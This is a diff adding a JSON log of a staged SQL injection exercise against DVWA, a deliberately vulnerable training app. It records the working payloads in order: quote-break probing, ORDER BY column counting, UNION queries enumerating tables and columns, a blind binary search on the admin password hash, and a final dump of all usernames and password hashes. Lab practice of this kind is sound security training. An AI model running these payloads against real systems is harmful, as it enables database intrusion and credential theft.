@@ -1,0 +1,197 @@
+[
+  {
+    "stage": "Stage1",
+    "query_fragment_injected": "(view source)",
+    "note": "High-security source reads $id from $_SESSION['id'] (set only via the session-input.php popup), unlike Low/Medium which read $_GET['id'] directly from the URL on every request.",
+    "response_excerpt": ""
+  },
+  {
+    "stage": "Stage2a",
+    "query_fragment_injected": "1'",
+    "note": "Unbalanced quote breaks the query -> DB/application error.",
+    "response_excerpt": "Something went wrong."
+  },
+  {
+    "stage": "Stage2b-true",
+    "query_fragment_injected": "1' OR '1'='1",
+    "note": "Always-true condition -> normal row is returned.",
+    "response_excerpt": "Home\nInstructions\nSetup / Reset DB\nBrute Force\nCommand Injection\nCSRF\nFile Inclusion\nFile Upload\nInsecure CAPTCHA\nSQL Injection\nSQL Injection (Blind)\nWeak Session IDs\nXSS (DOM)\nXSS (Reflected)\nXSS (Stored)\nCSP Bypass\nJavaScript Attacks\nAuthorisation Bypass\nOpen HTTP Redirect\nCryptography\nAPI\nAI Assi"
+  },
+  {
+    "stage": "Stage2c-false",
+    "query_fragment_injected": "1' AND '1'='2",
+    "note": "Always-false condition -> no row returned, no error.",
+    "response_excerpt": "Home\nInstructions\nSetup / Reset DB\nBrute Force\nCommand Injection\nCSRF\nFile Inclusion\nFile Upload\nInsecure CAPTCHA\nSQL Injection\nSQL Injection (Blind)\nWeak Session IDs\nXSS (DOM)\nXSS (Reflected)\nXSS (Stored)\nCSP Bypass\nJavaScript Attacks\nAuthorisation Bypass\nOpen HTTP Redirect\nCryptography\nAPI\nAI Assi"
+  },
+  {
+    "stage": "Stage3",
+    "query_fragment_injected": "1' ORDER BY 1-- -",
+    "note": "ORDER BY 1 -> OK",
+    "response_excerpt": "Home\nInstructions\nSetup / Reset DB\nBrute Force\nCommand Injection\nCSRF\nFile Inclusion\nFile Upload\nInsecure CAPTCHA\nSQL Injection\nSQL Injection (Blind)\nWeak Session IDs\nXSS (DOM)\nXSS (Reflected)\nXSS (St"
+  },
+  {
+    "stage": "Stage3",
+    "query_fragment_injected": "1' ORDER BY 2-- -",
+    "note": "ORDER BY 2 -> OK",
+    "response_excerpt": "Home\nInstructions\nSetup / Reset DB\nBrute Force\nCommand Injection\nCSRF\nFile Inclusion\nFile Upload\nInsecure CAPTCHA\nSQL Injection\nSQL Injection (Blind)\nWeak Session IDs\nXSS (DOM)\nXSS (Reflected)\nXSS (St"
+  },
+  {
+    "stage": "Stage3",
+    "query_fragment_injected": "1' ORDER BY 4-- -",
+    "note": "ORDER BY 4 -> ERROR (column does not exist)",
+    "response_excerpt": "Something went wrong."
+  },
+  {
+    "stage": "Stage3-conclusion",
+    "query_fragment_injected": "",
+    "note": "Column count = 2 (ORDER BY 2 succeeds, ORDER BY 4 fails; ORDER BY 3 also fails - confirmed below).",
+    "response_excerpt": ""
+  },
+  {
+    "stage": "Stage3-confirm",
+    "query_fragment_injected": "1' ORDER BY 3-- -",
+    "note": "ORDER BY 3 -> ERROR confirms exactly 2 columns.",
+    "response_excerpt": "Something went wrong."
+  },
+  {
+    "stage": "Stage4",
+    "query_fragment_injected": "0' UNION SELECT @@version, database()-- -",
+    "note": "Reveals MariaDB/MySQL version string and current database name.",
+    "response_excerpt": "Home\nInstructions\nSetup / Reset DB\nBrute Force\nCommand Injection\nCSRF\nFile Inclusion\nFile Upload\nInsecure CAPTCHA\nSQL Injection\nSQL Injection (Blind)\nWeak Session IDs\nXSS (DOM)\nXSS (Reflected)\nXSS (Stored)\nCSP Bypass\nJavaScript Attacks\nAuthorisation Bypass\nOpen HTTP Redirect\nCryptography\nAPI\nAI Assi"
+  },
+  {
+    "stage": "Stage5a",
+    "query_fragment_injected": "0' UNION SELECT GROUP_CONCAT(table_name SEPARATOR ', '), table_schema FROM information_schema.tables WHERE table_schema=database()-- -",
+    "note": "Lists every table in the current database.",
+    "response_excerpt": "Home\nInstructions\nSetup / Reset DB\nBrute Force\nCommand Injection\nCSRF\nFile Inclusion\nFile Upload\nInsecure CAPTCHA\nSQL Injection\nSQL Injection (Blind)\nWeak Session IDs\nXSS (DOM)\nXSS (Reflected)\nXSS (Stored)\nCSP Bypass\nJavaScript Attacks\nAuthorisation Bypass\nOpen HTTP Redirect\nCryptography\nAPI\nAI Assistant\nDVWA Security\nPHP Info\nAbout\nLogout\nVulnerability: SQL Injection\nClick here to change your ID."
+  },
+  {
+    "stage": "Stage5b",
+    "query_fragment_injected": "0' UNION SELECT GROUP_CONCAT(column_name SEPARATOR ', '), NULL FROM information_schema.columns WHERE table_name='users'-- -",
+    "note": "Lists every column in the 'users' table.",
+    "response_excerpt": "Home\nInstructions\nSetup / Reset DB\nBrute Force\nCommand Injection\nCSRF\nFile Inclusion\nFile Upload\nInsecure CAPTCHA\nSQL Injection\nSQL Injection (Blind)\nWeak Session IDs\nXSS (DOM)\nXSS (Reflected)\nXSS (Stored)\nCSP Bypass\nJavaScript Attacks\nAuthorisation Bypass\nOpen HTTP Redirect\nCryptography\nAPI\nAI Assistant\nDVWA Security\nPHP Info\nAbout\nLogout\nVulnerability: SQL Injection\nClick here to change your ID."
+  },
+  {
+    "stage": "Stage6-length",
+    "query_fragment_injected": "1' AND (SELECT LENGTH(password) FROM users WHERE user='admin')=28-- -",
+    "note": "FALSE",
+    "response_excerpt": ""
+  },
+  {
+    "stage": "Stage6-length",
+    "query_fragment_injected": "1' AND (SELECT LENGTH(password) FROM users WHERE user='admin')=29-- -",
+    "note": "FALSE",
+    "response_excerpt": ""
+  },
+  {
+    "stage": "Stage6-length",
+    "query_fragment_injected": "1' AND (SELECT LENGTH(password) FROM users WHERE user='admin')=30-- -",
+    "note": "FALSE",
+    "response_excerpt": ""
+  },
+  {
+    "stage": "Stage6-length",
+    "query_fragment_injected": "1' AND (SELECT LENGTH(password) FROM users WHERE user='admin')=31-- -",
+    "note": "FALSE",
+    "response_excerpt": ""
+  },
+  {
+    "stage": "Stage6-length",
+    "query_fragment_injected": "1' AND (SELECT LENGTH(password) FROM users WHERE user='admin')=32-- -",
+    "note": "TRUE",
+    "response_excerpt": ""
+  },
+  {
+    "stage": "Stage6-length-result",
+    "query_fragment_injected": "",
+    "note": "admin password hash length = 32 characters.",
+    "response_excerpt": ""
+  },
+  {
+    "stage": "Stage6-charsearch",
+    "query_fragment_injected": "1' AND ASCII(SUBSTRING((SELECT password FROM users WHERE user='admin'),1,1))>79-- -",
+    "note": "FALSE",
+    "response_excerpt": ""
+  },
+  {
+    "stage": "Stage6-charsearch",
+    "query_fragment_injected": "1' AND ASCII(SUBSTRING((SELECT password FROM users WHERE user='admin'),1,1))>55-- -",
+    "note": "FALSE",
+    "response_excerpt": ""
+  },
+  {
+    "stage": "Stage6-charsearch",
+    "query_fragment_injected": "1' AND ASCII(SUBSTRING((SELECT password FROM users WHERE user='admin'),1,1))>43-- -",
+    "note": "TRUE",
+    "response_excerpt": ""
+  },
+  {
+    "stage": "Stage6-charsearch",
+    "query_fragment_injected": "1' AND ASCII(SUBSTRING((SELECT password FROM users WHERE user='admin'),1,1))>49-- -",
+    "note": "TRUE",
+    "response_excerpt": ""
+  },
+  {
+    "stage": "Stage6-charsearch",
+    "query_fragment_injected": "1' AND ASCII(SUBSTRING((SELECT password FROM users WHERE user='admin'),1,1))>52-- -",
+    "note": "TRUE",
+    "response_excerpt": ""
+  },
+  {
+    "stage": "Stage6-charsearch",
+    "query_fragment_injected": "1' AND ASCII(SUBSTRING((SELECT password FROM users WHERE user='admin'),1,1))>54-- -",
+    "note": "FALSE",
+    "response_excerpt": ""
+  },
+  {
+    "stage": "Stage6-charsearch",
+    "query_fragment_injected": "1' AND ASCII(SUBSTRING((SELECT password FROM users WHERE user='admin'),1,1))>53-- -",
+    "note": "FALSE",
+    "response_excerpt": ""
+  },
+  {
+    "stage": "Stage6-char-result",
+    "query_fragment_injected": "",
+    "note": "First character of admin's password hash = '5' (ASCII 53), found via 7 TRUE/FALSE queries.",
+    "response_excerpt": ""
+  },
+  {
+    "stage": "Stage6-full-binary-search-sequence",
+    "steps": [
+      {
+        "query": "1' AND ASCII(SUBSTRING((SELECT password FROM users WHERE user='admin'),1,1))>79-- -",
+        "result": "FALSE"
+      },
+      {
+        "query": "1' AND ASCII(SUBSTRING((SELECT password FROM users WHERE user='admin'),1,1))>55-- -",
+        "result": "FALSE"
+      },
+      {
+        "query": "1' AND ASCII(SUBSTRING((SELECT password FROM users WHERE user='admin'),1,1))>43-- -",
+        "result": "TRUE"
+      },
+      {
+        "query": "1' AND ASCII(SUBSTRING((SELECT password FROM users WHERE user='admin'),1,1))>49-- -",
+        "result": "TRUE"
+      },
+      {
+        "query": "1' AND ASCII(SUBSTRING((SELECT password FROM users WHERE user='admin'),1,1))>52-- -",
+        "result": "TRUE"
+      },
+      {
+        "query": "1' AND ASCII(SUBSTRING((SELECT password FROM users WHERE user='admin'),1,1))>54-- -",
+        "result": "FALSE"
+      },
+      {
+        "query": "1' AND ASCII(SUBSTRING((SELECT password FROM users WHERE user='admin'),1,1))>53-- -",
+        "result": "FALSE"
+      }
+    ]
+  },
+  {
+    "stage": "Stage7",
+    "query_fragment_injected": "0' UNION SELECT user, password FROM users-- -",
+    "note": "Dumps every username + password hash in the users table.",
+    "response_excerpt": "Home\nInstructions\nSetup / Reset DB\nBrute Force\nCommand Injection\nCSRF\nFile Inclusion\nFile Upload\nInsecure CAPTCHA\nSQL Injection\nSQL Injection (Blind)\nWeak Session IDs\nXSS (DOM)\nXSS (Reflected)\nXSS (Stored)\nCSP Bypass\nJavaScript Attacks\nAuthorisation Bypass\nOpen HTTP Redirect\nCryptography\nAPI\nAI Assistant\nDVWA Security\nPHP Info\nAbout\nLogout\nVulnerability: SQL Injection\nClick here to change your ID.\nID: 0' UNION SELECT user, password FROM users-- -\nFirst name: admin\nSurname: 5f4dcc3b5aa765d61d8327deb882cf99\nID: 0' UNION SELECT user, password FROM users-- -\nFirst name: gordonb\nSurname: e99a18c428cb38d5f260853678922e03\nID: 0' UNION SELECT user, password FROM users-- -\nFirst name: 1337\nSurname: 8d3533d75ae2c3966d7e0d4fcc69216b\nID: 0' UNION SELECT user, password FROM users-- -\nFirst name: pablo\nSurname: 0d107d09f5bbe40cade3de5c71e9e9b7\nID: 0' UNION SELECT user, password FROM users-- -\nFirst name: smithy\nSurname: 5f4dcc3b5aa765d61d8327deb882cf99\nMore Information\nhttps://en.wikipedia.org/wiki/SQL_injection\nhttps://www.netsparker.com/blog/web-security/sql-injection-cheat-sheet/\nhttps://owasp.org/www-community/attacks/SQL_Injection\nhttps://bobby-tables.com/\n\n\n\nUsername: admin\nSecurity Level: high\nLocale: en\nSQLi DB: mysql\n\nDamn Vulnerable Web Application (DVWA)"
+  }
+]
